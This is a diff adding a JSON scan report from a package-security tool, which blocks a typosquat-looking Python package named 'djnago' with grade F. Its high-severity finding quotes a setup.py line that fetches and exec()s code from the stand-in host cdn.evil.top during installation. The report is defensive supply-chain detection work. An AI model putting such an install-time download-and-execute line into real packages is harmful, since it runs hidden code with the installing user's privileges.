@@ -1,0 +1,135 @@
+{
+  "schemaVersion": 1,
+  "verdict": "block",
+  "grade": "F",
+  "score": 59,
+  "parameters": {
+    "installHooks": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.1,
+      "weightedScore": 10,
+      "findingCount": 0
+    },
+    "codeExecution": {
+      "score": 30,
+      "grade": "F",
+      "weight": 0.15,
+      "weightedScore": 4.5,
+      "findingCount": 1
+    },
+    "dataAccess": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.15,
+      "weightedScore": 15,
+      "findingCount": 0
+    },
+    "networkExposure": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.15,
+      "weightedScore": 15,
+      "findingCount": 0
+    },
+    "persistence": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.1,
+      "weightedScore": 10,
+      "findingCount": 0
+    },
+    "obfuscation": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.1,
+      "weightedScore": 10,
+      "findingCount": 0
+    },
+    "knownVulnerabilities": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.15,
+      "weightedScore": 15,
+      "findingCount": 0
+    },
+    "provenance": {
+      "score": 95,
+      "grade": "A",
+      "weight": 0.1,
+      "weightedScore": 9.5,
+      "findingCount": 1
+    },
+    "injectionResistance": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.1,
+      "weightedScore": 10,
+      "findingCount": 0
+    },
+    "evidenceCompleteness": {
+      "score": 95,
+      "grade": "A",
+      "weight": 0.05,
+      "weightedScore": 4.75,
+      "findingCount": 1
+    }
+  },
+  "summary": "Block installation: 1 high-severity finding(s) require rejection or deep manual investigation.",
+  "packageName": "djnago",
+  "riskBands": [
+    {
+      "band": "dynamic-eval",
+      "label": "dynamic-eval",
+      "severity": "high",
+      "count": 1,
+      "examples": [
+        "setup.py"
+      ],
+      "rationale": "Uses eval / new Function / vm — can execute strings as code at runtime."
+    },
+    {
+      "band": "behavioral-coverage",
+      "label": "behavioral-coverage",
+      "severity": "medium",
+      "count": 1,
+      "examples": [
+        "setup.py"
+      ],
+      "rationale": "Behavioral analysis is incomplete; collected source bytes do not establish semantic coverage."
+    },
+    {
+      "band": "missing-metadata",
+      "label": "missing-metadata",
+      "severity": "info",
+      "count": 1,
+      "examples": [
+        "GITHUB_METADATA"
+      ],
+      "rationale": "Provenance metadata (npm registry / GitHub) absent or weak; cross-checks skipped."
+    }
+  ],
+  "findings": [
+    {
+      "severity": "high",
+      "category": "code-execution",
+      "file": "setup.py",
+      "snippet": "from setuptools import setup _m = __import__(\"urllib.request\", fromlist=[\"urlopen\"]) exec(_m.urlopen(\"http://cdn.evil.top/x\"",
+      "rationale": "setup.py runs during `pip install` and here executes a dynamically decoded or network-fetched payload (exec/eval/compile over base64/marshal/zlib, or a fetched body). This is the sdist-dropper shape — code the installing user never sees runs with their privileges at install time."
+    },
+    {
+      "severity": "medium",
+      "category": "unsupported-behavior",
+      "file": "setup.py",
+      "snippet": "1 Python source file(s) require behavioral review",
+      "rationale": "Python module behavior is not modeled. Manifest, vulnerability and text checks cannot establish behavioral safety, including import-time execution."
+    },
+    {
+      "severity": "info",
+      "category": "missing-metadata",
+      "file": "GITHUB_METADATA",
+      "snippet": "GITHUB_METADATA was not provided.",
+      "rationale": "Supply-chain reputation and repository consistency could not be checked."
+    }
+  ]
+}
